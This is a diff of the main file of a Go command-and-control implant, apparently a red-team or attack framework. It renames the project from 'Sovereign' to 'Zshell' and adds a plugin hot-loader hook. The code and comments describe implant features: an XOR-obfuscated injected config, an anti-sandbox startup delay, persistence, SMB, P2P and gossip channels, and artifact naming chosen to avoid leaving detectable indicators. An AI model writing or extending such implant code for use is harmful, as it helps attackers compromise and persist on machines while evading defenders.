@@ -16,7 +16,7 @@ import (
 	"strings"
 	"time"
 
-	"github.com/r0si/sovereign/pkg/peimage"
+	"github.com/r0si/zshell/pkg/peimage"
 )
 
 func init() {
@@ -52,6 +52,9 @@ func init() {
 	// Apply the injected runtime config block (XOR'd JSON blob) over defaults
 	// before any of the string vars are parsed below.
 	loadConfigBlob()
+	// Start the optional plugin_host directory hot-loader. The hook is a no-op
+	// when plugin_host was excluded at generation time.
+	startModuleHostWatchHook()
 
 	// Anti-sandbox startup delay: per-boot random sleep inside the configured
 	// window before any beacon or task runs. 0/0 (default) disables.
@@ -201,14 +204,14 @@ func init() {
 
 	persistencePrefix = PersistencePrefixStr
 	if persistencePrefix == "" {
-		persistencePrefix = "Sovereign"
+		persistencePrefix = "Zshell"
 	}
 	if v := os.Getenv("FORGEC2_PERSIST_PREFIX"); v != "" {
 		persistencePrefix = v
 	}
 
 	// Derive transport artifact names from the (operator-controlled) persistence
-	// prefix so the compiled implant never ships the literal "sovereign" as a pipe
+	// prefix so the compiled implant never ships the literal "zshell" as a pipe
 	// name or SSH username — those are trivial network/process IOCs.
 	if SMBPipeName == "" {
 		SMBPipeName = persistencePrefix
@@ -416,7 +419,7 @@ func main() {
 
 	setDPIAware()
 	if Debug {
-		fmt.Println(s(SSovereign), "Agent starting...")
+		fmt.Println(s(SZshell), "Agent starting...")
 	}
 
 	if Persist {
@@ -455,7 +458,7 @@ func main() {
 	// Debug note when running attached to an SMB parent pipe.
 	if getProtocol() == "smb" || getBeaconTransport() == "smb" {
 		if Debug {
-			fmt.Printf(s(SSovereign)+" SMB child mode, pipe: %s\n", smbPipeName)
+			fmt.Printf(s(SZshell)+" SMB child mode, pipe: %s\n", smbPipeName)
 		}
 	}
 
@@ -475,7 +478,7 @@ func main() {
 		go p2pParentListen()
 		go p2pCleanupStaleChildren()
 		if Debug {
-			fmt.Printf(s(SSovereign)+" P2P parent mode (%s) on %s\n", P2PMode, P2PListenAddr)
+			fmt.Printf(s(SZshell)+" P2P parent mode (%s) on %s\n", P2PMode, P2PListenAddr)
 		}
 	}
 
@@ -495,7 +498,7 @@ func main() {
 		if GossipListenAddr != "" {
 			go gossipListen()
 			if Debug {
-				fmt.Printf(s(SSovereign)+" Gossip listener on %s\n", GossipListenAddr)
+				fmt.Printf(s(SZshell)+" Gossip listener on %s\n", GossipListenAddr)
 			}
 		}
 	}
